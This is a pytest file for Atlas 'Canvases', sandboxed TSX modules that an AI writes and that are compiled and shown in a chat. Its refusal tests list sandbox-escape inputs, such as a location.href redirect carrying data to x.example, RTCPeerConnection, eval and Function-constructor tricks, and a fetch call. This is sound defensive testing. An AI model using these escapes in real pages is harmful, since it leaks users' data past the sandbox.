@@ -1,0 +1,339 @@
+"""Canvases: a module of Atlas's kit, type-checked and compiled on the server, shown in the chat
+as its card, the side pane reading its newest version
+(.scratch/files-and-documents/issues/16 and 17)."""
+
+import hashlib
+import shutil
+from contextlib import closing
+from pathlib import Path
+
+import pytest
+from fastapi.testclient import TestClient
+
+from atlas import paths
+from atlas.integrations.canvas_compiler import Compiled
+from atlas.store import canvases, published_files
+from atlas.store.db import connect
+from atlas.tools import canvases as canvas_tools
+from tests.api.rpc import Rpc
+from tests.api.test_automatic_routines import settled
+from tests.api.tool_runs import run_tool
+from tests.fakes.fake_openai import FakeOpenAI, ToolCall, conversation
+
+pytestmark = pytest.mark.skipif(shutil.which("node") is None, reason="Canvases compile with Node")
+
+PIPELINE = """import { Bars, Metrics, Page, Section, Table } from "atlas/canvas";
+
+const deals = [
+  { account: "Acme", stage: "Proposal", amount: 120000 },
+  { account: "Globex", stage: "Discovery", amount: 48000 },
+];
+
+export default function Pipeline() {
+  return (
+    <Page title="Q4 pipeline" width="wide">
+      <Metrics metrics={[{ label: "Open pipeline", value: "$168,000" }]} />
+      <Section heading="By account">
+        <Bars bars={deals.map((d) => ({ label: d.account, value: d.amount, display: "$" }))} />
+        <Table columns={["Account", "Stage"]} rows={deals.map((d) => [d.account, d.stage])} />
+      </Section>
+    </Page>
+  );
+}
+"""
+
+
+def test_a_canvas_with_metrics_a_chart_and_a_table_compiles_and_shows_in_the_chat(
+    fake_openai: FakeOpenAI, rpc: Rpc
+) -> None:
+    written = run_tool(fake_openai, rpc, "WriteCanvas", {"contents": PIPELINE}).result
+
+    assert written["file"]["kind"] == "canvas", written
+    assert written["file"]["name"] == "Q4 pipeline.canvas.tsx"
+    [card] = rpc.call("artifact.list", {"session_id": written["file"]["session_id"]})["files"]
+    assert card["id"] == written["file"]["id"]
+    shown = rpc.call("canvas.get", {"file_id": card["id"]})["canvas"]
+    assert (shown["title"], shown["version"]) == ("Q4 pipeline", 1)
+    assert 'require("atlas/canvas")' in shown["module"]
+    assert "canvas_1.Metrics" in shown["module"] and "__at" in shown["module"]
+
+
+@pytest.mark.parametrize(
+    ("change", "line", "column", "said"),
+    [
+        (('width="wide"', 'width="huge"'), 10, 31, "not assignable"),
+        (("export default", 'import fs from "node:fs";\nexport default'), 8, 16, "node:fs"),
+        (("  return (", '  fetch("https://example.com");\n  return ('), 9, 3, "fetch"),
+    ],
+)
+def test_a_canvas_that_fails_its_check_comes_back_with_line_and_column(
+    fake_openai: FakeOpenAI,
+    rpc: Rpc,
+    change: tuple[str, str],
+    line: int,
+    column: int,
+    said: str,
+) -> None:
+    broken = PIPELINE.replace(*change)
+
+    written = run_tool(fake_openai, rpc, "WriteCanvas", {"contents": broken}).result
+
+    assert "didn't compile" in written["error"]
+    [error] = written["errors"]
+    assert (error["line"], error["column"]) == (line, column) and said in error["message"]
+    assert f">{line:>5} | " in error["near"]
+    assert "file" not in written and written["canvas_id"]
+
+
+@pytest.mark.parametrize(
+    "reach",
+    [
+        'location.href = "https://x.example/?d=" + deals.length;',
+        'window.location.assign("https://x.example/");',
+        "const { fetch: f } = globalThis;\n  void f;",
+        'void (window as any)["RTCPeer" + "Connection"];',
+        "void new RTCPeerConnection();",
+        'void (0, eval)("1");',
+        'void (() => {}).constructor("return 1");',
+        'void new Function("return 1");',
+    ],
+)
+def test_a_canvas_reaching_past_its_frame_is_refused(
+    fake_openai: FakeOpenAI, rpc: Rpc, reach: str
+) -> None:
+    broken = PIPELINE.replace("  return (", f"  {reach}\n  return (")
+
+    written = run_tool(fake_openai, rpc, "WriteCanvas", {"contents": broken}).result
+
+    assert "didn't compile" in written["error"], written
+    assert written["errors"][0]["line"] == 9
+
+
+def test_a_canvas_that_writes_its_own_colour_is_refused(fake_openai: FakeOpenAI, rpc: Rpc) -> None:
+    painted = PIPELINE.replace("const deals", 'const accent = { color: "#ff0000" };\nconst deals')
+
+    written = run_tool(fake_openai, rpc, "WriteCanvas", {"contents": painted}).result
+
+    [error] = written["errors"]
+    assert "useCanvasTheme" in error["message"] and error["line"] == 3
+
+
+def test_data_that_looks_like_a_colour_or_names_a_network_call_compiles(
+    fake_openai: FakeOpenAI, rpc: Rpc
+) -> None:
+    data = PIPELINE.replace("000 }", '000, ticket: "#cafe", fetch: "weekly" }').replace(
+        "[d.account, d.stage]", "[d.account, d.ticket, d.fetch]"
+    )
+
+    written = run_tool(fake_openai, rpc, "WriteCanvas", {"contents": data}).result
+
+    assert written["file"]["kind"] == "canvas", written
+
+
+def test_a_follow_up_edits_the_canvas_it_made_and_its_card_shows_the_new_version(
+    fake_openai: FakeOpenAI, rpc: Rpc
+) -> None:
+    made = run_tool(fake_openai, rpc, "WriteCanvas", {"contents": PIPELINE}).result
+
+    edited = run_tool(
+        fake_openai,
+        rpc,
+        "EditCanvas",
+        {
+            "canvas_id": made["canvas_id"],
+            "edits": [{"old_string": '"$168,000"', "new_string": '"$212,000"'}],
+        },
+    ).result
+
+    assert (edited["canvas_id"], edited["version"]) == (made["canvas_id"], 2)
+    listed = run_tool(fake_openai, rpc, "ListCanvases", {}).result["canvases"]
+    assert [(c["canvas_id"], c["version"]) for c in listed] == [(made["canvas_id"], 2)]
+    # The first version's card opens the newest.
+    shown = rpc.call("canvas.get", {"file_id": made["file"]["id"]})["canvas"]
+    assert shown["version"] == 2 and "$212,000" in shown["module"]
+
+
+def test_a_broken_edit_keeps_the_last_version_showing_and_its_draft_takes_the_fix(
+    fake_openai: FakeOpenAI, rpc: Rpc
+) -> None:
+    made = run_tool(fake_openai, rpc, "WriteCanvas", {"contents": PIPELINE}).result
+    canvas_id = made["canvas_id"]
+
+    broken = run_tool(
+        fake_openai,
+        rpc,
+        "EditCanvas",
+        {"canvas_id": canvas_id, "old_string": 'width="wide"', "new_string": 'width="huge"'},
+    ).result
+
+    assert "version 1 keeps showing" in broken["error"]
+    assert broken["errors"][0]["line"] == 10
+    shown = rpc.call("canvas.get", {"file_id": made["file"]["id"]})["canvas"]
+    assert shown["version"] == 1
+    read = run_tool(fake_openai, rpc, "ReadCanvas", {"canvas_id": canvas_id}).result
+    assert 'width="huge"' in read["draft"] and 'width="wide"' in read["source"]
+
+    fixed = run_tool(
+        fake_openai,
+        rpc,
+        "EditCanvas",
+        {"canvas_id": canvas_id, "old_string": 'width="huge"', "new_string": 'width="full"'},
+    ).result
+
+    assert fixed["version"] == 2
+    assert "draft" not in run_tool(fake_openai, rpc, "ReadCanvas", {"canvas_id": canvas_id}).result
+
+
+def test_an_edit_that_matches_nothing_changes_nothing(fake_openai: FakeOpenAI, rpc: Rpc) -> None:
+    made = run_tool(fake_openai, rpc, "WriteCanvas", {"contents": PIPELINE}).result
+
+    missed = run_tool(
+        fake_openai,
+        rpc,
+        "EditCanvas",
+        {
+            "canvas_id": made["canvas_id"],
+            "edits": [
+                {"old_string": '"$168,000"', "new_string": '"$1"'},
+                {"old_string": "Initech", "new_string": "Hooli"},
+            ],
+        },
+    ).result
+
+    assert "Nothing was changed" in missed["error"] and "Edit 2" in missed["error"]
+    assert rpc.call("canvas.get", {"file_id": made["file"]["id"]})["canvas"]["version"] == 1
+
+
+def test_an_edit_built_on_a_version_that_moved_on_meanwhile_is_refused(
+    fake_openai: FakeOpenAI, rpc: Rpc, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    made = run_tool(fake_openai, rpc, "WriteCanvas", {"contents": PIPELINE}).result
+    compile_canvas = canvas_tools.compile_canvas
+
+    async def while_a_routine_lands_version_2(source: str) -> Compiled:
+        refreshed = PIPELINE.replace('"$168,000"', '"$190,000"').encode()
+        with closing(connect()) as database:
+            file = published_files.publish(
+                database,
+                task_id=made["file"]["task_id"],
+                session_id=made["file"]["session_id"],
+                name="Q4 pipeline.canvas.tsx",
+                content=refreshed,
+                digest=hashlib.sha256(refreshed).hexdigest(),
+                now=1,
+            )
+            canvases.add_version(
+                database,
+                made["canvas_id"],
+                source=refreshed.decode(),
+                module="refreshed",
+                file_id=file.id,
+                title="Q4 pipeline",
+                now=1,
+            )
+        return await compile_canvas(source)
+
+    monkeypatch.setattr(canvas_tools, "compile_canvas", while_a_routine_lands_version_2)
+    edited = run_tool(
+        fake_openai,
+        rpc,
+        "EditCanvas",
+        {"canvas_id": made["canvas_id"], "old_string": "Globex", "new_string": "Initech"},
+    ).result
+
+    assert "changed while" in edited["error"] and "ReadCanvas" in edited["error"]
+    shown = rpc.call("canvas.get", {"file_id": made["file"]["id"]})["canvas"]
+    assert (shown["version"], shown["module"]) == (2, "refreshed")
+    files = rpc.call("artifact.list", {"session_id": made["file"]["session_id"]})["files"]
+    assert len(files) == 2
+
+
+def test_a_routine_run_rewrites_its_canvas_with_the_week_s_numbers(
+    fake_openai: FakeOpenAI, rpc: Rpc
+) -> None:
+    made = run_tool(fake_openai, rpc, "WriteCanvas", {"contents": PIPELINE}).result
+    routine_id = rpc.call(
+        "routine.save",
+        {
+            "name": "Monday pipeline",
+            "instruction": "Refresh my Q4 pipeline Canvas each Monday.",
+            "trigger": {"kind": "schedule", "cron": "0 9 * * 1"},
+        },
+    )["routine"]["id"]
+    fake_openai.reply(
+        ToolCall(
+            "WriteCanvas",
+            {
+                "canvas_id": made["canvas_id"],
+                "contents": PIPELINE.replace('"$168,000"', '"$190,000"'),
+            },
+        )
+    )
+    fake_openai.reply("The pipeline Canvas has this week's numbers.")
+
+    task = settled(rpc, rpc.call("routine.run", {"routine_id": routine_id})["task_id"])
+
+    assert task["status"] == "completed"
+    shown = rpc.call("canvas.get", {"file_id": made["file"]["id"]})["canvas"]
+    assert shown["version"] == 2 and "$190,000" in shown["module"]
+
+
+def test_a_message_about_a_clicked_part_reaches_the_model_naming_its_place(
+    fake_openai: FakeOpenAI, rpc: Rpc
+) -> None:
+    made = run_tool(fake_openai, rpc, "WriteCanvas", {"contents": PIPELINE}).result
+    session_id = made["file"]["session_id"]
+    fake_openai.reply("I'll make Acme's bar the one that stands out.")
+
+    rpc.call(
+        "prompt.submit",
+        {
+            "session_id": session_id,
+            "text": "Make this one stand out",
+            "canvas_selection": {
+                "file_id": made["file"]["id"],
+                "at": "14:9",
+                "block": "Bars",
+                "row": 0,
+                "text": "Acme $",
+            },
+        },
+    )
+    rpc.events_until_complete(session_id=session_id)
+
+    [*_, said] = [
+        str(item["content"])
+        for item in conversation(fake_openai.requests[-1])
+        if item.get("type") == "message" and item.get("role") == "user"
+    ]
+    assert said.startswith("Make this one stand out\n\n<canvas_selection")
+    assert f'<canvas_selection canvas_id="{made["canvas_id"]}"' in said
+    assert 'source="source.canvas.tsx:14:9" block="Bars" row="0"' in said
+
+
+def test_the_website_frames_a_canvas_version_sealed_behind_the_user_s_sign_in(
+    fake_openai: FakeOpenAI,
+    rpc: Rpc,
+    client: TestClient,
+    browser: TestClient,
+    tmp_path: Path,
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    runtime = tmp_path / "runtime.js"
+    runtime.write_text("window.AtlasCanvas = { mount() {} }; // the kit")
+    monkeypatch.setattr(paths, "canvas_runtime", lambda: runtime)
+    titled = {"contents": PIPELINE, "title": 'Q3 "Pipeline" & Café'}
+    file_id = run_tool(fake_openai, rpc, "WriteCanvas", titled).result["file"]["id"]
+
+    drawn = client.get(f"/canvases/{file_id}", params={"theme": "dark"})
+
+    assert drawn.status_code == 200
+    assert "// the kit" in drawn.text and "$168,000" in drawn.text
+    assert 'data-theme="dark"' in drawn.text
+    assert "<title>Q3 &quot;Pipeline&quot; &amp; Café</title>" in drawn.text
+    policy = drawn.headers["content-security-policy"]
+    assert "sandbox allow-scripts" in policy and "default-src 'none'" in policy
+    assert "webrtc 'block'" in policy
+    assert "frame-ancestors 'self'" in policy and "allow-same-origin" not in policy
+    assert browser.get(f"/canvases/{file_id}").status_code == 401
+    assert client.get("/canvases/nothing").status_code == 404
